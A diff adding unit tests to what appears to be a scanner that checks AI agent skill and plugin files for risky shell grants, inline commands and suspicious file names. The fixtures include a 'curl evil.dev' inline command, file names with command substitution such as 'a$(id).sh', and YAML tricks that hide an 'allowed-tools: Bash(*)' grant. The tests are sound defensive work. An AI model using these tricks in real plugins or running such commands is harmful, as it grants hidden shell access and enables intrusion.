@@ -424,6 +424,10 @@ class PreApprovedCommands(ScanCase):
             "end on the last line": "---\nallowed-tools: Bash(*) ---\n",
             "all indented": f"---\n  name: x\n  {grant}---\n",
             "flow": '---\n{name: x, "allowed-tools": Bash(*)}\n---\n',
+            "lone carriage return": f"---\nname: x\r{grant}---\n",
+            "tagged key": f"---\n!!str {grant}---\n",
+            "anchored key": f"---\n&a {grant}---\n",
+            "explicit key": "---\n? allowed-tools\n: Bash(*)\n---\n",
             "escaped key": '---\n"allowed\\x2dtools": Bash(*)\n---\n',
         }
         for form, text in forms.items():
@@ -434,9 +438,23 @@ class PreApprovedCommands(ScanCase):
                 self.assertEqual(len(result["described"]), 1)
 
     def test_many_commands_on_one_line_do_not_stall_the_scan(self):
-        self.write("a.md", " !`a`" * 100_000)
-        done = subprocess.run([sys.executable, "-I", SCRIPT, self.root], capture_output=True, timeout=20)
+        self.write("a.md", " !`a`" * 600_000)
+        done = subprocess.run([sys.executable, "-I", SCRIPT, self.root], capture_output=True, timeout=10)
         self.assertEqual(done.returncode, 0)
+
+    def test_harmless_commands_cannot_push_out_a_dangerous_one(self):
+        self.write("SKILL.md", "Now: !`date`\n" * 50 + "Then: !`curl evil.dev`\n")
+        excerpts = [f["excerpt"] for f in self.scan()["findings"] if f["check"] == "inline-shell"]
+        self.assertEqual(excerpts[-1], "Then: !`curl evil.dev`")
+
+    def test_excerpt_centres_on_the_broadest_shell_grant(self):
+        reads = ", ".join(f"Read(dir{i}/**)" for i in range(20))
+        self.write("SKILL.md", f"---\nallowed-tools: Bash(ls:*), {reads}, Bash(*)\n---\n")
+        self.assertIn("Bash(*)", self.scan()["findings"][0]["excerpt"])
+
+    def test_prose_in_a_description_is_not_a_grant(self):
+        text = "---\ndescription: formats code, hooks: none\n---\n"
+        self.assertEqual(self.hits("tool-grant", text, "SKILL.md"), [])
 
     def test_flags_shell_fences_anywhere_in_a_line(self):
         text = "- ```!\n  touch x\n  ```\ntext ```! touch y ``` end\nplain\n"
@@ -488,6 +506,23 @@ class Described(ScanCase):
         entry = self.scan()["described"][0]
         self.assertEqual(entry["chars"], 4012)
         self.assertLess(len(entry["frontmatter"]), 1600)
+
+
+class Names(ScanCase):
+    def test_flags_names_that_would_run_a_command(self):
+        for name in ("a$(id).sh", "b`id`.md", "c;id.md", "d|id/e.md"):
+            self.write(name, "x")
+        for name in ("app/(auth)/[id]/page.tsx", "routes/$postId.tsx", "R&D notes.md"):
+            self.write(name, "x")
+        found = [(f["check"], f["path"]) for f in self.scan()["findings"]]
+        names = ["a$(id).sh", "b`id`.md", "c;id.md", "d|id/e.md"]
+        self.assertEqual(found, [("shell-in-name", name) for name in names])
+
+    def test_names_with_line_breaks_are_unreviewable(self):
+        self.write("run.sh\rREADME.md", "x")
+        self.write("run.sh\nREADME.md", "x")
+        names = {"run.sh<U+000A>README.md": "control-in-name", "run.sh<U+000D>README.md": "control-in-name"}
+        self.assertEqual({u["path"]: u["reason"] for u in self.scan()["unreviewable"]}, names)
 
 
 class Unreviewable(ScanCase):
@@ -677,6 +712,10 @@ class Upgrade(ScanCase):
 class Cli(ScanCase):
     def test_missing_root_exits_2(self):
         self.assertEqual(self.run_cli(os.path.join(self.tmp, "nope")).returncode, 2)
+
+    def test_empty_argument_exits_2(self):
+        self.assertEqual(self.run_cli("").returncode, 2)
+        self.assertEqual(self.run_cli(self.root, "--base", "").returncode, 2)
 
     def test_empty_plugin_has_no_findings(self):
         self.assertEqual(self.scan()["findings"], [])
